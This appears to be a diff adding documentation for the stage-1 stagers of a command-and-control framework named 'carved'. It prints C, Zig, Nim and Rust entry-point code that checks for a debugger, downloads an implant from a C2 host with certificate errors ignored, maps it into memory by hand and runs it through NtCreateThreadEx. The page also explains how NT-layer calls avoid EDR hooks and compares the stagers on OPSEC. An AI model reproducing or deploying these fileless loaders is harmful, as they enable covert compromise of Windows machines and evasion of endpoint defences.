@@ -1,0 +1,244 @@
+---
+title: "Stage-1 loaders: C, Zig, Nim, and Rust stagers"
+description: "How carved's four stager loaders download implant.exe and map it into memory using NT APIs, with size and OPSEC tradeoffs for each language implementation."
+---
+
+carved ships four functionally identical stage-1 loaders, each implemented in a different language. Every stager follows the same three-step pattern: download the implant PE from the C2 listener, map it into memory by hand using NT APIs, and execute its entry point in a new thread. Nothing is written to disk. The language choice affects only binary size and toolchain requirements — the behaviour and evasion properties are the same across all four.
+
+## What Every Stager Does
+
+<Steps>
+  <Step title="Anti-debug check">
+    All four stagers call `IsDebuggerPresent` on entry and exit cleanly if a debugger is detected. The check happens before any network activity.
+  </Step>
+  <Step title="Resolve NT functions">
+    Each stager resolves four functions from `ntdll.dll` at runtime via `GetProcAddress`:
+    - `NtAllocateVirtualMemory`
+    - `NtProtectVirtualMemory`
+    - `NtCreateThreadEx`
+    - `NtWaitForSingleObject`
+
+    Using NT-layer functions instead of their `kernel32` wrappers reduces the number of API calls that pass through EDR hooks in userspace.
+  </Step>
+  <Step title="Download implant.exe">
+    The stager connects to the configured C2 host and port using WinHTTP and issues a `GET /implant` request. An `X-Download-Key` header is included — the server rejects the request if the key does not match. When TLS is enabled the stager sets `WINHTTP_FLAG_SECURE` and ignores certificate validation errors to support self-signed certificates. Memory for the incoming bytes is allocated with `NtAllocateVirtualMemory` and grows dynamically if needed.
+  </Step>
+  <Step title="Map the PE into memory">
+    The raw bytes are parsed as a PE file. The stager manually:
+    1. Validates the DOS and NT signatures
+    2. Allocates virtual memory for `SizeOfImage` bytes
+    3. Copies PE headers and all sections to their virtual addresses
+    4. Applies base relocations (types `IMAGE_REL_BASED_DIR64` and `IMAGE_REL_BASED_HIGHLOW`)
+    5. Resolves the import table (`LoadLibraryA` + `GetProcAddress` per entry)
+    6. Sets per-section memory protections with `NtProtectVirtualMemory`
+  </Step>
+  <Step title="Execute via NtCreateThreadEx">
+    The entry point (`AddressOfEntryPoint + mapped base`) is passed directly to `NtCreateThreadEx`. The stager then calls `NtWaitForSingleObject` on the returned thread handle, blocking until the implant exits.
+  </Step>
+</Steps>
+
+## Stager Configuration
+
+Configuration is baked in at compile time by `build.sh`. The source files use placeholder tokens that the build script replaces with `sed` before compilation:
+
+| Placeholder | Description |
+|-------------|-------------|
+| `HOST_PLACEHOLDER` | C2 server IP or hostname |
+| `PORT_PLACEHOLDER` | C2 listener port (integer) |
+| `USE_TLS_PLACEHOLDER` | Boolean — enables `WINHTTP_FLAG_SECURE` and cert error suppression |
+| `DOWNLOAD_KEY_PLACEHOLDER` | Pre-shared string sent in `X-Download-Key` header |
+
+## Size Comparison
+
+| Stager | Output | Size | Notes |
+|--------|--------|------|-------|
+| C | `stager_c.exe` | ~10 KB | Smallest; compiled with mingw-w64 |
+| Zig | `stager_zig.exe` | ~10 KB | Comparable to C; no runtime overhead |
+| Nim | `stager_nim.exe` | ~137 KB | Larger due to Nim runtime and winim package |
+| Rust | `stager_rust.exe` | ~247 KB | Largest; includes Rust standard library |
+
+All four produce a `windows` subsystem binary (no console window) and are functionally identical. Choose based on your opsec requirements or available toolchain.
+
+## Language Comparisons
+
+<Tabs>
+  <Tab title="C">
+    The C stager is the smallest and has the fewest dependencies. It uses the Windows `WINAPI` calling convention directly and links only against `winhttp.lib`. The entire PE mapping and download logic fits in approximately 275 lines.
+
+    ```c
+    // stager/stager.c — entry point
+    int WINAPI WinMain(HINSTANCE hInstance, HINSTANCE hPrevInstance,
+                       LPSTR lpCmdLine, int nCmdShow) {
+      if (IsDebuggerPresent())
+        return 0;
+
+      if (!ResolveFuncs())
+        return 1;
+
+      DWORD size = 0;
+      PBYTE pe =
+          Download(L"HOST_PLACEHOLDER", PORT_PLACEHOLDER, L"/implant", &size);
+      if (!pe || size < 0x100)
+        return 1;
+
+      PVOID entry = NULL;
+      if (!MapPE(pe, size, &entry))
+        return 1;
+
+      HANDLE hThread = NULL;
+      if (!NT_SUCCESS(fnNtCreateThreadEx(&hThread, THREAD_ALL_ACCESS, NULL,
+                                         (HANDLE)-1, entry, NULL, 0, 0, 0, 0,
+                                         NULL)))
+        return 1;
+
+      fnNtWaitForSingleObject(hThread, FALSE, NULL);
+      return 0;
+    }
+    ```
+
+    **Toolchain:** `x86_64-w64-mingw32-gcc` with `-mwindows -O2 -s`
+
+    **Tradeoffs:** Smallest binary, no runtime, most portable across build environments, but requires mingw-w64.
+  </Tab>
+  <Tab title="Zig">
+    The Zig stager achieves the same binary size as C with the benefit of Zig's compile-time safety. It defines all PE structures as `extern struct` and uses Zig's `comptime` constants for the TLS flag. The entry point is `WinMainCRTStartup` to suppress the console window without relying on a subsystem flag in a linker script.
+
+    ```zig
+    // stager/stager.zig — entry point
+    pub export fn WinMainCRTStartup() callconv(WINAPI) noreturn {
+        const ret = wWinMain();
+        std.process.exit(@intCast(ret));
+    }
+
+    fn wWinMain() c_int {
+        if (IsDebuggerPresent() != 0) return 0;
+        if (!resolveFuncs()) return 1;
+
+        const path: [*:0]const u16 = &[_:0]u16{ '/', 'i', 'm', 'p', 'l', 'a', 'n', 't' };
+        const result = download(HOST.ptr, PORT, path) orelse return 1;
+        if (result.size < 0x100) return 1;
+
+        const entry = mapPE(result.buf, result.size) orelse return 1;
+
+        var hThread: ?HANDLE = null;
+        if (!nt_success(fnNtCreateThreadEx.?(
+            &hThread, THREAD_ALL_ACCESS, null, currentProcess(), entry,
+            null, 0, 0, 0, 0, null))) return 1;
+
+        _ = fnNtWaitForSingleObject.?(hThread.?, 0, null);
+        return 0;
+    }
+    ```
+
+    **Toolchain:** `zig build` targeting `x86_64-windows`
+
+    **Tradeoffs:** Same size as C, compile-time type safety, no C runtime dependency, but requires Zig 0.15+.
+  </Tab>
+  <Tab title="Nim">
+    The Nim stager uses the `winim` package for Windows type definitions, which simplifies type casting at the cost of a larger binary. The Nim runtime and winim add ~127 KB over the raw C equivalent.
+
+    ```nim
+    # stager/stager.nim — entry point
+    proc main(): int32 =
+      if IsDebuggerPresent() != 0:
+        return 0
+
+      if not resolveFuncs():
+        return 1
+
+      let hostW = newWideCString(STAGER_HOST)
+      let pathW = newWideCString("/implant")
+
+      let (buf, size) = download(
+        cast[LPCWSTR](&hostW[0]), STAGER_PORT.INTERNET_PORT,
+        cast[LPCWSTR](&pathW[0]))
+      if buf == nil or size < 0x100:
+        return 1
+
+      let entry = mapPE(buf, size)
+      if entry == nil:
+        return 1
+
+      var hThread: HANDLE = 0
+      if not ntSuccess(fnNtCreateThreadEx(
+          addr hThread, THREAD_ALL_ACCESS, nil, cast[HANDLE](-1),
+          entry, nil, 0, 0, 0, 0, nil)):
+        return 1
+
+      discard fnNtWaitForSingleObject(hThread, 0, nil)
+      return 0
+
+    when isMainModule:
+      quit(main())
+    ```
+
+    **Toolchain:** Nim 2.0+ with `nimble install winim`; compiled with `-d:release --app:gui`
+
+    **Tradeoffs:** Readable source, winim covers the Windows type surface, but binary is ~137 KB and requires Nim and winim installed.
+  </Tab>
+  <Tab title="Rust">
+    The Rust stager uses `#![windows_subsystem = "windows"]` to suppress the console, declares all Windows types manually with `#[repr(C)]` structs, and links `kernel32` and `winhttp` via `#[link]` attributes. All unsafe Windows API calls are contained in a single `unsafe` block in `main`.
+
+    ```rust
+    // stager/stager.rs — entry point
+    fn main() {
+        unsafe {
+            if IsDebuggerPresent() != 0 {
+                return;
+            }
+            if !resolve_funcs() {
+                return;
+            }
+
+            let path: [u16; 9] = [
+                b'/' as u16, b'i' as u16, b'm' as u16, b'p' as u16,
+                b'l' as u16, b'a' as u16, b'n' as u16, b't' as u16, 0,
+            ];
+
+            let (buf, size) = download(HOST.as_ptr(), PORT, path.as_ptr());
+            if buf.is_null() || size < 0x100 {
+                return;
+            }
+
+            let entry = map_pe(buf, size);
+            if entry.is_null() {
+                return;
+            }
+
+            let mut thread: HANDLE = null_mut();
+            if !nt_success((FN_NT_CREATE_THREAD.unwrap())(
+                &mut thread, THREAD_ALL_ACCESS, null_mut(),
+                -1isize as HANDLE, entry, null_mut(), 0, 0, 0, 0, null_mut(),
+            )) {
+                return;
+            }
+
+            (FN_NT_WAIT.unwrap())(thread, 0, null());
+        }
+    }
+    ```
+
+    **Toolchain:** `rustup target add x86_64-pc-windows-gnu`; built with `--release`
+
+    **Tradeoffs:** Largest binary (~247 KB) due to the Rust standard library, but idiomatic Rust with borrow-checker safety guarantees and no external package dependencies beyond the standard library.
+  </Tab>
+</Tabs>
+
+## Memory Protection Per Section
+
+All four stagers apply the correct memory protection to each mapped PE section after resolving imports. The logic is the same across all implementations:
+
+```
+section characteristics → memory protection
+─────────────────────────────────────────────────────────────
+MEM_EXECUTE | MEM_WRITE  → PAGE_EXECUTE_READWRITE
+MEM_EXECUTE              → PAGE_EXECUTE_READ
+MEM_WRITE                → PAGE_READWRITE
+(default)                → PAGE_READONLY
+```
+
+This mirrors what the Windows loader would do, ensuring the implant runs correctly without leaving unnecessarily permissive memory regions open.
+
+<Warning>
+  The C stager uses `winhttp.lib` for the download step rather than communicating directly with `afd.sys`. Only the implant itself uses the `afd.sys` bypass for C2 traffic. The stager's single download request will be visible to userspace network monitoring tools.
+</Warning>
